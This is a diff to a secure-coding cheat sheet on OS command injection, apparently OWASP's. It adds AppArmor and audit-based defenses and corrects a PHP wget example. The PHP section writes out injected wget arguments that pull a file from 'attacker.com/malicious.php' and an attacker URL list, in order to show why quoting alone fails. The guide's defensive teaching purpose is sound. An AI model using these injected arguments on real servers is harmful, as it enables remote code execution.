@@ -100,6 +100,9 @@ These additional defenses are:
 
 - Applications should run using the lowest privileges that are required to accomplish the necessary tasks.
 - If possible, create isolated accounts with limited privileges that are only used for a single task.
+- Limit which programs the process can start with a sandbox or an enforced mandatory access control profile, such as the [AppArmor execute permissions](https://apparmor.net/reference/profiles-quick-reference/#execute-permissions). This blocks programs the profile does not allow. It does not check the arguments of allowed programs, so avoid allowing shells or unconfined (`ux`) execution.
+- Detect unexpected commands at runtime with system-level auditing, such as Linux [audit syscall rules](https://man7.org/linux/man-pages/man7/audit.rules.7.html) for `execve` and `execveat`, which covers programs in every language. Alert on programs the application should not start. [Linux `EXECVE` records](https://github.com/linux-audit/audit-documentation/blob/main/specs/messages/message-dictionary.csv) can include command arguments, which can contain passwords or access tokens: restrict access to the records and mask secrets before forwarding them (see [data to exclude](Logging_Cheat_Sheet.md#data-to-exclude) in the Logging Cheat Sheet). Detection supplements the primary defenses above and does not replace them.
+    - In CPython 3.8 and later, an [audit hook](https://docs.python.org/3/library/sys.html#sys.addaudithook) can observe [calls such as `subprocess.Popen` and `os.system`](https://docs.python.org/3/library/audit_events.html). Use it for logging and detection, not as a reliable block: code in the same process can disable or bypass it.
 
 ## Code examples
 
@@ -221,7 +224,7 @@ Process p = pb.start();
 
 PHP exposes two helper functions when you must pass user input to a shell: `escapeshellarg()` and `escapeshellcmd()`.
 
-`escapeshellarg()`:  Ensures the user can pass only one parameter to the command, cannot add extra parameters, and cannot execute a different command.
+`escapeshellarg()`:  Ensures the user can pass only one parameter to the command, cannot add extra parameters, and cannot execute a different command. The program may still read that parameter as an option.
 
 `escapeshellcmd()`: Ensures the user can execute only the intended command, can pass unlimited parameters, but cannot execute other commands.
 
@@ -231,7 +234,7 @@ For example, consider this code using `wget` with `escapeshellcmd()`:
 
 ```php
 $url = $_GET['url'];
-$command = 'wget --directory-prefix=..\temp ' . $url;
+$command = 'wget --directory-prefix=../temp ' . $url;
 system(escapeshellcmd($command));
 ```
 
@@ -243,21 +246,23 @@ http://victim.com/download.php?url=--directory-prefix=. http://attacker.com/mali
 
 `escapeshellcmd()` will still allow this extra parameter meaning the attacker can override the original `--directory-prefix` option, save the file in the current directory and then achieve remote command execution on the server.
 
-The safe approach is to use `escapeshellarg()` so that the URL is treated as a single argument:
+Use `escapeshellarg()` to keep the URL as a single argument, and put `--` before it so that `wget` [stops reading options](https://man7.org/linux/man-pages/man1/wget.1.html):
 
 ```php
 $url = $_GET['url'];
-$command = 'wget --directory-prefix=..\temp ' . escapeshellarg($url);
+$command = 'wget --directory-prefix=../temp -- ' . escapeshellarg($url);
 system($command);
 ```
 
 Now the malicious input becomes:
 
 ```text
-wget --directory-prefix=..\temp '--directory-prefix=. http://attacker.com/malicious.php'
+wget --directory-prefix=../temp -- '--directory-prefix=. http://attacker.com/malicious.php'
 ```
 
-Here, the second `--directory-prefix` is part of the quoted string, not a real option, so the attack fails.
+Here, `wget` treats the quoted value as an invalid URL, so the attack fails. Quoting alone is not enough: without `--`, `wget` still reads a quoted value that starts with `-` as an option. For example, `--input-file=http://attacker.com/urls.txt` makes it fetch the URLs in the attacker's list.
+
+`--` does not check where the URL points. Match the host exactly against an allowlist and apply [SSRF protections](Server_Side_Request_Forgery_Prevention_Cheat_Sheet.md).
 
 In addition, it is good security practice to follow these recommendations:  
 
